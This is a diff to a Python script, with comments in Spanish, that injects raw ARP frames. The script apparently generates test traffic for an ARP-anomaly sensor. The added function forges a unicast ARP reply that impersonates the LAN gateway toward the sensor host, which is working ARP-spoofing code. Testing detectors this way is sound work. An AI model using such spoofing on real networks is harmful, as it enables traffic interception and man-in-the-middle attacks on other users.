@@ -1,24 +1,19 @@
 import socket
 import threading
 import time
-import struct
+import struct  
 from pathlib import Path
-import psutil
+import sys
 
 ETH_P_ARP = 0x0806
 ARP_REQUEST = 1
 ARP_REPLY = 2
 lock = threading.Lock()
 
-def detectInterface():
-    return next(
-        (
-            nombre
-            for nombre, info in psutil.net_if_stats().items()
-            if info.isup and Path(f"/sys/class/net/{nombre}/wireless").exists()
-        ),
-        None,
-    )
+GATEWAY_IP = "192.168.0.1"
+MAC_FALSA_GW = "02:00:00:00:00:bb"
+MAC_SENSOR = "54:c9:ff:02:dc:ac"   # MAC del host donde corre sensor.py
+IP_SENSOR = "192.168.0.104"        # IP del host
 
 #Función para construir la trama arp en la cual se empaqueta la cabecera Ethernet (14 bytes) + mensaje arp (38 bytes)
 def construir_trama(mac_src: str, ip_src: str, mac_dst: str, ip_dst: str, op: int) -> bytes:
@@ -75,15 +70,24 @@ def simular_una_mac_varias_ips(sock: socket.socket, mac_atacante: str, ips: list
         print(f"[MULTI-IP] MAC {mac_atacante} reclama IP {ip}")
         time.sleep(0.3)
 
-sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(ETH_P_ARP))
-sock.bind(("eth0", 0))
+def simular_suplantacion_gateway(sock: socket.socket, gateway_ip: str, mac_falsa: str, mac_sensor: str, ip_sensor: str):
+    time.sleep(0.8)
+    trama = construir_trama(mac_falsa, gateway_ip, mac_sensor, ip_sensor, ARP_REPLY)
+    enviar_trama(sock, trama)
+    print(f"[SPOOF GW] {gateway_ip} anunciado con MAC {mac_falsa} (unicast a {mac_sensor})")
 
-gateway = "192.168.1.1"
+interface = sys.argv[1]
+
+sock = socket.socket(socket.AF_PACKET, socket.SOCK_RAW, socket.htons(ETH_P_ARP))
+sock.bind((interface, 0))
+
+gateway = "192.168.0.1"
 hilos = [
-    threading.Thread(target=simular_cliente, args=(sock, "192.168.1.10", "02:00:00:00:00:10", gateway)),
-    threading.Thread(target=simular_cliente, args=(sock, "192.168.1.11", "02:00:00:00:00:11", gateway)),
-    threading.Thread(target=simular_cambio_mac_ip, args=(sock, "192.168.1.20", ["02:00:00:00:00:20", "02:00:00:00:00:99"])),
-    threading.Thread(target=simular_una_mac_varias_ips, args=(sock, "02:00:00:00:00:aa", ["192.168.1.51", "192.168.1.52", "192.168.1.53", "192.168.1.54"])),
+    threading.Thread(target=simular_cliente, args=(sock, "192.168.0.10", "02:00:00:00:00:10", gateway)),
+    threading.Thread(target=simular_cliente, args=(sock, "192.168.0.11", "02:00:00:00:00:11", gateway)),
+    threading.Thread(target=simular_cambio_mac_ip, args=(sock, "192.168.0.20", ["02:00:00:00:00:20", "02:00:00:00:00:99"])),
+    threading.Thread(target=simular_una_mac_varias_ips, args=(sock, "02:00:00:00:00:aa", ["192.168.0.51", "192.168.0.52", "192.168.0.53", "192.168.0.54"])),
+    threading.Thread(target=simular_suplantacion_gateway, args=(sock, GATEWAY_IP, MAC_FALSA_GW, MAC_SENSOR, IP_SENSOR)),
 ]
 
 for h in hilos:
